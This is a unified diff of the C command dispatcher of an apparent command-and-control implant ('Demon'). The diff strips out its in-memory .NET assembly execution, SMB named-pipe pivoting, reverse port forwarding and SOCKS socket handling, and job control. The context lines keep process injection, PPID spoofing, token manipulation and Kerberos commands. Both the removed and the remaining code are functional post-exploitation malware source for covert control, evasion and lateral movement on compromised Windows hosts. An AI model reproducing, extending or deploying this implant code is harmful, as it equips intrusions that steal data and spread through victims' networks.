@@ -8,10 +8,8 @@
 #include <core/MiniStd.h>
 #include <core/SleepObf.h>
 #include <core/Download.h>
-#include <core/Dotnet.h>
 #include <core/Kerberos.h>
 #include <core/CoffeeLdr.h>
-#include <core/HwBpEngine.h>
 #include <inject/Inject.h>
 #include <inject/Stomp.h>
 
@@ -51,24 +49,19 @@ static LONG NTAPI ExitCrashGuardHandler( struct _EXCEPTION_POINTERS *ExceptionIn
 SEC_DATA DEMON_COMMAND DemonCommands[] = {
         { .ID = DEMON_COMMAND_SLEEP,                    .Function = CommandSleep                    },
         { .ID = DEMON_COMMAND_CHECKIN,                  .Function = CommandCheckin                  },
-        { .ID = DEMON_COMMAND_JOB,                      .Function = CommandJob                      },
         { .ID = DEMON_COMMAND_PROC,                     .Function = CommandProc                     },
         { .ID = DEMON_COMMAND_PROC_PPID_SPOOF,          .Function = CommandProcPpidSpoof            },
         { .ID = DEMON_COMMAND_PROC_LIST,                .Function = CommandProcList                 },
         { .ID = DEMON_COMMAND_FS,                       .Function = CommandFS                       },
         { .ID = DEMON_COMMAND_INLINE_EXECUTE,           .Function = CommandInlineExecute            },
-        { .ID = DEMON_COMMAND_ASSEMBLY_INLINE_EXECUTE,  .Function = CommandAssemblyInlineExecute    },
-        { .ID = DEMON_COMMAND_ASSEMBLY_VERSIONS,        .Function = CommandAssemblyListVersion      },
         { .ID = DEMON_COMMAND_CONFIG,                   .Function = CommandConfig                   },
         { .ID = DEMON_COMMAND_SCREENSHOT,               .Function = CommandScreenshot               },
-        { .ID = DEMON_COMMAND_PIVOT,                    .Function = CommandPivot                    },
         { .ID = DEMON_COMMAND_NET,                      .Function = CommandNet                      },
         { .ID = DEMON_COMMAND_INJECT_DLL,               .Function = CommandInjectDLL                },
         { .ID = DEMON_COMMAND_INJECT_SHELLCODE,         .Function = CommandInjectShellcode          },
         { .ID = DEMON_COMMAND_SPAWN_DLL,                .Function = CommandSpawnDLL                 },
         { .ID = DEMON_COMMAND_TOKEN,                    .Function = CommandToken                    },
         { .ID = DEMON_COMMAND_TRANSFER,                 .Function = CommandTransfer                 },
-        { .ID = DEMON_COMMAND_SOCKET,                   .Function = CommandSocket                   },
         { .ID = DEMON_COMMAND_KERBEROS,                 .Function = CommandKerberos                 },
         { .ID = DEMON_COMMAND_MEM_FILE,                 .Function = CommandMemFile                  },
         { .ID = DEMON_COMMAND_UNINSTALL,                .Function = CommandUninstall                },
@@ -190,17 +183,13 @@ VOID CommandDispatcher( VOID )
         /* Check if there is something that a process output is available or check if the jobs are still alive. */
         JobCheckList();
 
-        /* Check if we have something in our Pivots connection and sends back the output from the pipes */
-        PivotPush();
 
         /* push any download chunks we have. */
         DownloadPush();
 
         /* push any dotnet output we have. */
-        DotnetPush();
 
         /* push any new clients or output from the sockets */
-        SocketPush();
 
     } while ( TRUE );
 
@@ -234,88 +223,6 @@ VOID CommandSleep( PPARSER Parser )
     PackageTransmit( Package );
 }
 
-VOID CommandJob( PPARSER Parser )
-{
-    PUTS( "Job" )
-    PPACKAGE Package = PackageCreate( DEMON_COMMAND_JOB );
-    DWORD    Command = ParserGetInt32( Parser );
-
-    PackageAddInt32( Package, Command );
-
-    switch ( Command )
-    {
-        case DEMON_COMMAND_JOB_LIST:
-        {
-            PUTS( "Job::list" )
-            PJOB_DATA JobList = Instance->Jobs;
-
-            do {
-                if ( JobList )
-                {
-                    PRINTF( "Job => JobID:[%d] Type:[%d] State:[%d]\n", JobList->JobID, JobList->Type, JobList->State )
-
-                    PackageAddInt32( Package, JobList->JobID );
-                    PackageAddInt32( Package, JobList->Type );
-                    PackageAddInt32( Package, JobList->State );
-
-                    JobList = JobList->Next;
-                } else
-                    break;
-
-            } while ( TRUE );
-
-            break;
-        }
-
-        case DEMON_COMMAND_JOB_SUSPEND:
-        {
-            PUTS( "Job::suspend" )
-            DWORD JobID   = ParserGetInt32( Parser );
-            BOOL  Success = JobSuspend( JobID );
-
-            PRINTF( "JobID:[%d] Success:[%d]", JobID, Success )
-
-            PackageAddInt32( Package, JobID   );
-            PackageAddInt32( Package, Success );
-
-            break;
-        }
-
-        case DEMON_COMMAND_JOB_RESUME:
-        {
-            PUTS( "Job::resume" )
-            DWORD JobID   = ParserGetInt32( Parser );
-            BOOL  Success = JobResume( JobID );
-
-            PackageAddInt32( Package, JobID   );
-            PackageAddInt32( Package, Success );
-
-            break;
-        }
-
-        case DEMON_COMMAND_JOB_KILL_REMOVE:
-        {
-            PUTS( "Job::kill" )
-            DWORD JobID   = ParserGetInt32( Parser );
-            BOOL  Success = JobKill( JobID );
-
-            PackageAddInt32( Package, JobID   );
-            PackageAddInt32( Package, Success );
-
-            break;
-        }
-    }
-
-    PackageTransmit( Package );
-}
-
-/*
- * 命令 27：PPID 欺骗。
- *
- * 载荷：小端 u32，目标父进程 PID；0 表示恢复为真实父进程。
- * 回包：同样的 u32，团队端据此更新 Agent 信息里的 ProcessPPID。
- * 只保存配置，真正生效在 ProcessCreate()。
- */
 VOID CommandProcPpidSpoof( PPARSER Parser )
 {
     PPACKAGE Package = NULL;
@@ -1812,163 +1719,6 @@ VOID CommandToken( PPARSER Parser )
     PackageTransmit( Package );
 }
 
-VOID CommandAssemblyInlineExecute( PPARSER Parser )
-{
-    if ( ! Instance->Dotnet )
-    {
-        BUFFER Buffer       = { 0 };
-        BUFFER AssemblyData = { 0 };
-        BUFFER AssemblyArgs = { 0 };
-
-        Instance->Dotnet            = MmHeapAlloc( sizeof( DOTNET_ARGS ) );
-        Instance->Dotnet->RequestID = Instance->CurrentRequestID;
-        Instance->Dotnet->Invoked   = FALSE;
-
-        /* Parse Pipe Name */
-        Buffer.Buffer = ParserGetWString( Parser, &Buffer.Length );
-        Instance->Dotnet->PipeName.Buffer = MmHeapAlloc( Buffer.Length + sizeof( WCHAR ) );
-        Instance->Dotnet->PipeName.Length = Buffer.Length;
-        MemCopy( Instance->Dotnet->PipeName.Buffer, Buffer.Buffer, Instance->Dotnet->PipeName.Length );
-
-        /* Parse AppDomain Name */
-        Buffer.Buffer = ParserGetWString( Parser, &Buffer.Length );
-        Instance->Dotnet->AppDomainName.Buffer = MmHeapAlloc( Buffer.Length + sizeof( WCHAR ) );
-        Instance->Dotnet->AppDomainName.Length = Buffer.Length;
-        MemCopy( Instance->Dotnet->AppDomainName.Buffer, Buffer.Buffer, Instance->Dotnet->AppDomainName.Length );
-
-        /* Parse Net Version */
-        Buffer.Buffer = ParserGetWString( Parser, &Buffer.Length );
-        Instance->Dotnet->NetVersion.Buffer = MmHeapAlloc( Buffer.Length + sizeof( WCHAR ) );
-        Instance->Dotnet->NetVersion.Length = Buffer.Length;
-        MemCopy( Instance->Dotnet->NetVersion.Buffer, Buffer.Buffer, Instance->Dotnet->NetVersion.Length );
-
-        /* Parse Assembly MemFile */
-        ULONG32 MemFileID = ParserGetInt32( Parser );
-        PMEM_FILE MemFile = GetMemFile( MemFileID );
-        AssemblyData.Buffer = NULL;
-        AssemblyData.Length = 0;
-
-        if ( MemFile && MemFile->IsCompleted )
-        {
-            AssemblyData.Buffer = MemFile->Data;
-            AssemblyData.Length = MemFile->Size;
-        }
-        else if ( MemFile && ! MemFile->IsCompleted )
-        {
-            PRINTF( "MemFile [%x] was not completed\n", MemFileID );
-        }
-        else
-        {
-            PRINTF( "MemFile [%x] not found\n", MemFileID );
-        }
-
-        /* Parse Argument */
-        AssemblyArgs.Buffer = ParserGetWString( Parser, &Buffer.Length );
-
-        PRINTF(
-            "Parsed Arguments:         \n"
-            " - PipeName     [%d]: %ls \n"
-            " - AppDomain    [%d]: %ls \n"
-            " - NetString    [%d]: %ls \n"
-            " - AssemblyArgs [%d]: %ls \n"
-            " - AssemblyData [%d]: %p  \n",
-            Instance->Dotnet->PipeName.Length,      Instance->Dotnet->PipeName.Buffer,
-            Instance->Dotnet->AppDomainName.Length, Instance->Dotnet->AppDomainName.Buffer,
-            Instance->Dotnet->NetVersion.Length,    Instance->Dotnet->NetVersion.Buffer,
-            AssemblyArgs.Length,                   AssemblyArgs.Buffer,
-            AssemblyData.Length,                   AssemblyData.Buffer
-        )
-
-        if ( ! DotnetExecute( AssemblyData, AssemblyArgs ) )
-        {
-            PPACKAGE Package = PackageCreate( DEMON_COMMAND_ASSEMBLY_INLINE_EXECUTE );
-            PackageAddInt32( Package, DOTNET_INFO_FAILED );
-            PackageTransmit( Package );
-
-            DotnetClose();
-        }
-
-        PUTS( "Finished with Assembly inline execute" )
-    }
-    else
-    {
-        PUTS( "Dotnet instance already running." )
-    }
-}
-
-VOID CommandAssemblyListVersion( PPARSER Parser )
-{
-    PPACKAGE         Package      = PackageCreate( DEMON_COMMAND_ASSEMBLY_VERSIONS );
-    PICLRMetaHost    pClrMetaHost = { NULL };
-    PIEnumUnknown    pEnumClr     = { NULL };
-    PICLRRuntimeInfo pRunTimeInfo = { NULL };
-
-    if ( RtMscoree() )
-    {
-        if ( Instance->Win32.CLRCreateInstance( &xCLSID_CLRMetaHost, &xIID_ICLRMetaHost, (LPVOID*)&pClrMetaHost ) == S_OK )
-        {
-            if ( ( pClrMetaHost )->lpVtbl->EnumerateInstalledRuntimes( pClrMetaHost, &pEnumClr ) == S_OK )
-            {
-                DWORD dwStringSize = 0;
-                while ( TRUE )
-                {
-                    IUnknown *UPTR      = { 0 };
-                    ULONG    fetched    = 0;
-
-                    if ( pEnumClr->lpVtbl->Next( pEnumClr, 1, &UPTR, &fetched ) == S_OK )
-                    {
-                        pRunTimeInfo = ( PICLRRuntimeInfo ) UPTR;
-                        if ( pRunTimeInfo->lpVtbl->GetVersionString( pRunTimeInfo, NULL, &dwStringSize ) == HRESULT_FROM_WIN32( ERROR_INSUFFICIENT_BUFFER ) && dwStringSize > 0 )
-                        {
-                            LPVOID Version = Instance->Win32.LocalAlloc( LPTR, dwStringSize );
-
-                            if ( pRunTimeInfo->lpVtbl->GetVersionString( pRunTimeInfo, Version, &dwStringSize ) == S_OK )
-                            {
-                                PRINTF( "Version[ %d ]: %ls\n", dwStringSize, Version );
-                                PackageAddWString( Package, Version );
-                            }
-
-                            Instance->Win32.LocalFree( Version );
-                            Version = NULL;
-                            dwStringSize = 0;
-                        }
-                        else
-                            PUTS("Failed get Version String")
-                    }
-                    else break;
-                }
-            }
-            else
-                PUTS("Failed to enumerate")
-        }
-        else
-            PUTS("Failed to CLRCreateInstance");
-    }
-    else
-        PUTS("Failed to load mscoree.dll")
-
-
-    if ( pClrMetaHost )
-    {
-        pClrMetaHost->lpVtbl->Release( pClrMetaHost );
-        pClrMetaHost = NULL;
-    }
-
-    if ( pEnumClr )
-    {
-        pEnumClr->lpVtbl->Release( pEnumClr );
-        pEnumClr = NULL;
-    }
-
-    if ( pRunTimeInfo )
-    {
-        pRunTimeInfo->lpVtbl->Release( pRunTimeInfo );
-        pRunTimeInfo = NULL;
-    }
-
-    PackageTransmit( Package );
-}
-
 VOID CommandConfig( PPARSER Parser )
 {
     PPACKAGE Package = PackageCreate( DEMON_COMMAND_CONFIG );
@@ -2569,181 +2319,6 @@ VOID CommandNet( PPARSER Parser )
     PackageTransmit( Package );
 }
 
-VOID CommandPivot( PPARSER Parser )
-{
-    PPACKAGE Package = PackageCreate( DEMON_COMMAND_PIVOT );
-    DWORD    Pivot   = ParserGetInt32( Parser );
-
-    PackageAddInt32( Package, Pivot );
-
-    PRINTF( "Pivot => %d\n", Pivot );
-
-    switch ( Pivot )
-    {
-        case DEMON_PIVOT_LIST:
-        {
-            PUTS( "DEMON_PIVOT_LIST" )
-            PPIVOT_DATA TempList = Instance->SmbPivots;
-
-            do
-            {
-                if ( TempList )
-                {
-                    PRINTF( "Pivot List => DemonId:[%x] Named Pipe:[%ls]\n", TempList->DemonID, TempList->PipeName.Buffer )
-
-                    PackageAddInt32( Package, TempList->DemonID );
-                    PackageAddWString( Package, TempList->PipeName.Buffer );
-
-                    TempList = TempList->Next;
-                } else break;
-            }
-            while ( TRUE );
-
-            break;
-        }
-
-        case DEMON_PIVOT_SMB_CONNECT:
-        {
-            PUTS( "DEMON_PIVOT_SMB_CONNECT" )
-
-            DWORD  BytesSize = 0;
-            PVOID  Output    = NULL;
-            BUFFER PipeName  = { 0 };
-
-            PipeName.Buffer = ParserGetBytes( Parser, &PipeName.Length );
-
-            if ( PivotAdd( PipeName, &Output, &BytesSize ) )
-            {
-                PRINTF( "Successful connected: %x : %d\n", Output, BytesSize )
-
-                PackageAddInt32( Package, TRUE );
-                PackageAddBytes( Package, Output, BytesSize );
-
-                MemSet( Output, 0, BytesSize );
-                Instance->Win32.LocalFree( Output );
-                Output = NULL;
-
-#ifdef DEBUG
-                PPIVOT_DATA TempList = Instance->SmbPivots;
-
-                PUTS( "Smb Pivots : [ " );
-                do {
-                    if ( TempList )
-                    {
-                        PRINTF( "%x\n", TempList->DemonID );
-                        TempList = TempList->Next;
-                    } else
-                        break;
-                } while ( TRUE );
-                PUTS( "]" );
-#endif
-            }
-            else
-            {
-                PUTS( "Failed to connect" )
-                PackageAddInt32( Package, FALSE );
-                PackageAddInt32( Package, NtGetLastError() );
-            }
-
-            break;
-        }
-
-        case DEMON_PIVOT_SMB_DISCONNECT:
-        {
-            DWORD AgentID = ParserGetInt32( Parser );
-            DWORD Success = FALSE;
-
-            Success = PivotRemove( AgentID );
-
-            PackageAddInt32( Package, Success );
-            PackageAddInt32( Package, AgentID );
-
-            break;
-        }
-
-        case DEMON_PIVOT_SMB_CONNECT_ACK:
-        {
-            PUTS( "DEMON_PIVOT_SMB_CONNECT_ACK" )
-
-            DWORD    TempId   = ParserGetInt32( Parser );
-            UINT32   DataSize = 0;
-            PBYTE    Data     = ParserGetBytes( Parser, &DataSize );
-            PPIVOT_DATA PivotData = PivotGet( TempId );
-
-            if ( PivotData && Data && DataSize >= sizeof( UINT32 ) )
-            {
-                UINT32 ChildId = 0;
-                BUFFER Out     = { 0 };
-
-                MemCopy( &ChildId, Data, sizeof( UINT32 ) );
-                PivotData->DemonID = ChildId;
-                Out.Buffer = Data;
-                Out.Length = DataSize;
-
-                if ( ! PipeWrite( PivotData->Handle, &Out ) )
-                    PACKAGE_ERROR_WIN32
-                else
-                    PRINTF( "Pivot handshake ack written to agent %x\n", ChildId )
-            }
-            else
-                PRINTF( "Pivot handshake ack target %x not found\n", TempId )
-
-            return;
-        }
-
-        case DEMON_PIVOT_SMB_COMMAND:
-        {
-            PUTS( "DEMON_PIVOT_SMB_COMMAND" )
-
-            UINT32      DemonId   = ParserGetInt32( Parser );
-            BUFFER      Data      = { 0 };
-            PPIVOT_DATA TempList  = Instance->SmbPivots;
-            PPIVOT_DATA PivotData = NULL;
-            Data.Buffer           = ParserGetBytes( Parser, &Data.Length );
-
-            if ( ! Data.Buffer || ! Data.Length )
-            {
-                PUTS( "Can't send empty data to pivot" )
-                return;
-            }
-
-            do
-            {
-                if ( TempList ) {
-                    // if the specified demon was found break the loop
-                    if ( TempList->DemonID == DemonId ) {
-                        PivotData = TempList;
-                        break;
-                    }
-                    // select the next pivot
-                    TempList = TempList->Next;
-                } else break;
-            } while ( TRUE );
-
-            if ( PivotData )
-            {
-                if ( ! PipeWrite( PivotData->Handle, &Data ) )
-                {
-                    PUTS( "PipeWrite failed" )
-                    PACKAGE_ERROR_WIN32
-                }
-                else
-                    PRINTF( "Successfully wrote 0x%x bytes of data to demon %x\n", Data.Length, DemonId )
-            } else PRINTF( "Didn't found demon pivot %x\n", DemonId )
-
-            // DEMON_PIVOT_SMB_COMMAND does not send any response
-            // TODO: send confirmation that it worked?
-            //       this message colides with PivotPush
-            return;
-        }
-
-        default: break;
-    }
-
-    PUTS( "Pivot transport" )
-    PackageTransmit( Package );
-}
-
 VOID CommandTransfer( PPARSER Parser )
 {
     DWORD          Command  = 0;
@@ -2870,344 +2445,6 @@ VOID CommandTransfer( PPARSER Parser )
 
             break;
         }
-    }
-
-    PackageTransmit( Package );
-}
-
-VOID CommandSocket( PPARSER Parser )
-{
-    PPACKAGE     Package = NULL;
-    PSOCKET_DATA Socket  = NULL;
-    DWORD        Command = 0;
-
-    Package = PackageCreate( DEMON_COMMAND_SOCKET );
-    Command = ParserGetInt32( Parser );
-
-    PackageAddInt32( Package, Command );
-    switch ( Command )
-    {
-        case SOCKET_COMMAND_RPORTFWD_ADD: PUTS( "Socket::RPortFwdAdd" )
-        {
-            DWORD LclAddr = 0;
-            DWORD LclPort = 0;
-            DWORD FwdAddr = 0;
-            DWORD FwdPort = 0;
-
-            // TODO: add support for IPv6
-
-            /* Parse Host and Port to bind to */
-            LclAddr = ParserGetInt32( Parser );
-            LclPort = ParserGetInt32( Parser );
-
-            /* Parse Host and Port to forward port to */
-            FwdAddr = ParserGetInt32( Parser );
-            FwdPort = ParserGetInt32( Parser );
-
-            /* Create a reverse port forward socket and insert it into the linked list. */
-            Socket = SocketNew( 0, SOCKET_TYPE_REVERSE_PORTFWD, TRUE, LclAddr, NULL, LclPort, FwdAddr, FwdPort, 0 );
-
-            /* if Socket is not NULL then we managed to start a socket. */
-            PackageAddInt32( Package, Socket ? TRUE : FALSE );
-            PackageAddInt32( Package, Socket ? Socket->ID : 0 );
-
-            /* Add our Bind Host & Port data */
-            PackageAddInt32( Package, LclAddr );
-            PackageAddInt32( Package, LclPort );
-
-            /* Add our Forward Host & Port data */
-            PackageAddInt32( Package, FwdAddr );
-            PackageAddInt32( Package, FwdPort );
-
-            break;
-        }
-
-        case SOCKET_COMMAND_RPORTFWD_LIST: PUTS( "Socket::RPortFwdList" )
-        {
-            Socket = Instance->Sockets;
-
-            for ( ;; )
-            {
-                if ( ! Socket )
-                    break;
-
-                if ( Socket->ShouldRemove ) {
-                    Socket = Socket->Next;
-                    continue;
-                }
-
-                if ( Socket->Type == SOCKET_TYPE_REVERSE_PORTFWD )
-                {
-                    PackageAddInt32( Package, Socket->ID );
-
-                    /* Add our Bind Host & Port data */
-                    PackageAddInt32( Package, Socket->IPv4 );
-                    PackageAddInt32( Package, Socket->LclPort );
-
-                    /* Add our Forward Host & Port data */
-                    PackageAddInt32( Package, Socket->FwdAddr );
-                    PackageAddInt32( Package, Socket->FwdPort );
-                }
-
-                Socket = Socket->Next;
-            }
-
-            break;
-        }
-
-        case SOCKET_COMMAND_RPORTFWD_REMOVE: PUTS( "Socket::RPortFwdRemove" )
-        {
-            DWORD SocketID = 0;
-
-            SocketID = ParserGetInt32( Parser );
-            Socket   = Instance->Sockets;
-
-            for ( ;; )
-            {
-                if ( ! Socket )
-                    break;
-
-                if ( Socket->Type == SOCKET_TYPE_REVERSE_PORTFWD && Socket->ID == SocketID )
-                {
-                    Socket->ShouldRemove = TRUE;
-                }
-                else if ( Socket->Type == SOCKET_TYPE_CLIENT && Socket->ParentID == SocketID )
-                {
-                    Socket->ShouldRemove = TRUE;
-                }
-
-                Socket = Socket->Next;
-            }
-
-            /* we don't want to send the message now.
-             * send it while we are free and closing the socket. */
-            PackageDestroy( Package ); Package = NULL;
-
-            return;
-        }
-
-        case SOCKET_COMMAND_RPORTFWD_CLEAR: PUTS( "Socket::RPortFwdClear" )
-        {
-            Socket = Instance->Sockets;
-
-            for ( ;; )
-            {
-                if ( ! Socket )
-                    break;
-
-                if ( Socket->Type == SOCKET_TYPE_REVERSE_PORTFWD || Socket->Type == SOCKET_TYPE_CLIENT )
-                    Socket->ShouldRemove = TRUE;
-
-                Socket = Socket->Next;
-            }
-
-            /* we don't want to send the message now.
-             * send it while we are free and closing the sockets. */
-            PackageDestroy( Package ); Package = NULL;
-            return;
-        }
-
-        case SOCKET_COMMAND_SOCKSPROXY_ADD: PUTS( "Socket::SocksProxyAdd" )
-        {
-            /* TODO: implement */
-
-            break;
-        }
-
-        case SOCKET_COMMAND_WRITE: PUTS( "Socket::Write" )
-        {
-            DWORD  SocketID = 0;
-            BUFFER Data     = { 0 };
-            BOOL   Success  = FALSE;
-            DWORD  Type     = SOCKET_TYPE_NONE;
-
-            /* Parse arguments */
-            SocketID    = ParserGetInt32( Parser );
-            Data.Buffer = ParserGetBytes( Parser, &Data.Length );
-
-            /* get Sockets list */
-            Socket = Instance->Sockets;
-
-            for ( ;; )
-            {
-                if ( ! Socket )
-                {
-                    PRINTF( "Could not find socket: %x\n", SocketID )
-                    break;
-                }
-
-                if ( Socket->ShouldRemove ) {
-                    Socket = Socket->Next;
-                    continue;
-                }
-
-                if ( Socket->ID == SocketID )
-                {
-                    Type = Socket->Type;
-
-                    /* write the data to the socket */
-                    if ( Instance->Win32.send( Socket->Socket, Data.Buffer, Data.Length, 0 ) != SOCKET_ERROR )
-                    {
-                        PRINTF( "Sent 0x%x bytes to Socket %x\n", Data.Length, SocketID )
-                        Success = TRUE;
-                    }
-                    else
-                    {
-                        PRINTF( "Sending 0x%x bytes to Socket %x failed with %d\n", Data.Length, SocketID, Instance->Win32.WSAGetLastError() );
-                    }
-
-                    break;
-                }
-
-                Socket = Socket->Next;
-            }
-
-            if ( Success )
-            {
-                /* destroy the package and exit this command function */
-                PackageDestroy( Package ); Package = NULL;
-                return;
-            }
-            else
-            {
-                /* report the error to the teamserver */
-                PackageAddInt32( Package, SocketID );
-                PackageAddInt32( Package, Type );
-                PackageAddInt32( Package, FALSE );
-                PackageAddInt32( Package, Instance->Win32.WSAGetLastError() );
-            }
-        }
-
-        case SOCKET_COMMAND_CONNECT: PUTS( "Socket::Connect" )
-        {
-            DWORD  ScId       = 0;
-            BYTE   ATYP       = 0;
-            UINT32 HostIpSize = 0;
-            PBYTE  HostIp     = NULL;
-            BOOL   UseIpv4    = TRUE;
-            DWORD  IPv4       = 0;
-            PBYTE  IPv6       = NULL;
-            INT16  Port       = 0;
-            LPSTR  Domain     = NULL;
-            UINT32 ErrorCode  = 0;
-
-            /* parse arguments */
-            ScId   = ParserGetInt32( Parser );
-            ATYP   = ParserGetByte( Parser );
-            HostIp = ParserGetBytes( Parser, &HostIpSize );
-            Port   = ParserGetInt16( Parser );
-
-            if ( ATYP == 1 )
-            {
-                // IPv4
-                IPv4  = 0;
-                IPv4 |= ( HostIp[0] << ( 8 * 0 ));
-                IPv4 |= ( HostIp[1] << ( 8 * 1 ));
-                IPv4 |= ( HostIp[2] << ( 8 * 2 ));
-                IPv4 |= ( HostIp[3] << ( 8 * 3 ));
-            }
-            else if ( ATYP == 3 )
-            {
-                // DOMAINNAME
-
-                // make sure there is a nullbyte at the end of the domain
-                Domain = Instance->Win32.LocalAlloc( LPTR, HostIpSize + 1 );
-                MemCopy( Domain, HostIp, HostIpSize );
-
-                IPv4 = DnsQueryIPv4( (LPSTR)Domain );
-
-                // if the domain does not have an IPv4, try with IPv6
-                if ( ! IPv4 )
-                {
-                    IPv6    = DnsQueryIPv6( (LPSTR)Domain );
-                    UseIpv4 = FALSE;
-                }
-
-                Instance->Win32.LocalFree( Domain );
-            }
-            else if ( ATYP == 4 )
-            {
-                // IPv6
-                IPv6    = Instance->Win32.LocalAlloc( LPTR, 16 );
-                MemCopy( IPv6, HostIp, 16 );
-                UseIpv4 = FALSE;
-            }
-
-            PRINTF( "Socket ID: %x\n", ScId )
-
-            /* check if address is not 0 */
-            if ( IPv4 || IPv6 )
-            {
-                /* Create a socks proxy socket and insert it into the linked list. */
-                if ( ( Socket = SocketNew( 0, SOCKET_TYPE_REVERSE_PROXY, UseIpv4, IPv4, IPv6, Port, 0, 0, 0 ) ) )
-                {
-                    Socket->ID = ScId;
-                    ErrorCode = 0;
-                }
-                else
-                {
-                    ErrorCode = NtGetLastError();
-                    PRINTF( "Connect failed with %d\n", ErrorCode )
-                }
-
-                PackageAddInt32( Package, Socket ? TRUE : FALSE );
-            }
-            else
-            {
-                PRINTF( "Could not resolve domain: %s\n", Domain );
-                // error code for "Host unreachable"
-                ErrorCode = WSAEHOSTUNREACH;
-                PackageAddInt32( Package, FALSE );
-            }
-
-            PackageAddInt32( Package, ScId );
-            PackageAddInt32( Package, ErrorCode );
-
-            if ( IPv6 )
-            {
-                Instance->Win32.LocalFree( IPv6 );
-                IPv6 = NULL;
-            }
-
-            break;
-        }
-
-        case SOCKET_COMMAND_CLOSE: PUTS( "Socket::Close" )
-        {
-            DWORD SocketID = 0;
-
-            /* parse arguments */
-            SocketID = ParserGetInt32( Parser );
-
-            PRINTF( "SocketID: %x\n", SocketID );
-
-            /* get Sockets list */
-            Socket = Instance->Sockets;
-
-            for ( ;; )
-            {
-                if ( ! Socket )
-                    break;
-
-                if ( Socket->ID == SocketID )
-                {
-                    PRINTF( "Found socket: %x\n", Socket->ID )
-
-                    Socket->ShouldRemove = TRUE;
-
-                    break;
-                }
-
-                Socket = Socket->Next;
-            }
-
-            /* destroy the package and exit this command function */
-            PackageDestroy( Package ); Package = NULL;
-
-            return;
-        }
-
-        default: break;
     }
 
     PackageTransmit( Package );
@@ -3705,14 +2942,10 @@ VOID CommandExit( PPARSER Parser )
     SIZE_T            ImageSize     = 0;
     PJOB_DATA         JobList       = Instance->Jobs;
     DWORD             JobID         = 0;
-    PSOCKET_DATA      SocketList    = Instance->Sockets;
-    PSOCKET_DATA      SocketEntry   = NULL;
     PDOWNLOAD_DATA    DownloadList  = Instance->Downloads;
     PDOWNLOAD_DATA    DownloadEntry = NULL;
     PMEM_FILE         MemFileList   = Instance->MemFiles;
     PMEM_FILE         MemFileEntry  = NULL;
-    PPIVOT_DATA       SmbPivotList  = Instance->SmbPivots;
-    PPIVOT_DATA       SmbPivotEntry = NULL;
     PCOFFEE_KEY_VALUE KeyValueList  = Instance->CoffeKeyValueStore;
     PCOFFEE_KEY_VALUE KeyValueEntry = NULL;
     PVOID             ExitGuardVeh  = NULL;
@@ -3722,11 +2955,6 @@ VOID CommandExit( PPARSER Parser )
     g_ExitGuardNtTerminateProcess = Instance->Win32.NtTerminateProcess;
     if ( Instance->Win32.RtlAddVectoredExceptionHandler )
         ExitGuardVeh = Instance->Win32.RtlAddVectoredExceptionHandler( TRUE, ExitCrashGuardHandler );
-
-    /* Destroy HwBpEngine VEH handler (if active from .NET execution) before
-     * cleanup — prevents conflict with the exit crash guard. */
-    if ( Instance->HwBpEngine )
-        HwBpEngineDestroy( NULL );
 
     if ( Parser )
     {
@@ -3750,25 +2978,6 @@ VOID CommandExit( PPARSER Parser )
         JobList = JobList->Next;
 
         JobKill( JobID );
-    }
-
-    // close all sockets
-    for ( ;; )
-    {
-        if ( ! SocketList )
-            break;
-
-        SocketEntry = SocketList;
-        SocketList = SocketList->Next;
-
-        if ( SocketEntry->Socket )
-        {
-            Instance->Win32.closesocket( SocketEntry->Socket );
-            SocketEntry->Socket = 0;
-        }
-
-        MemSet( SocketEntry, 0, sizeof( SOCKET_DATA ) );
-        MmHeapFree( SocketEntry );
     }
 
     // remove downloads
@@ -3807,19 +3016,6 @@ VOID CommandExit( PPARSER Parser )
 #ifdef TRANSPORT_HTTP
     DATA_FREE( Instance->ProxyForUrl, Instance->SizeOfProxyForUrl );
 #endif
-
-    // disconnect from all smb pivots
-    for ( ;; )
-    {
-        if ( ! SmbPivotList ) {
-            break;
-        }
-
-        SmbPivotEntry = SmbPivotList;
-        SmbPivotList  = SmbPivotList->Next;
-
-        PivotRemove( SmbPivotEntry->DemonID );
-    }
 
     // free all key/values from COFFs
     for ( ;; )
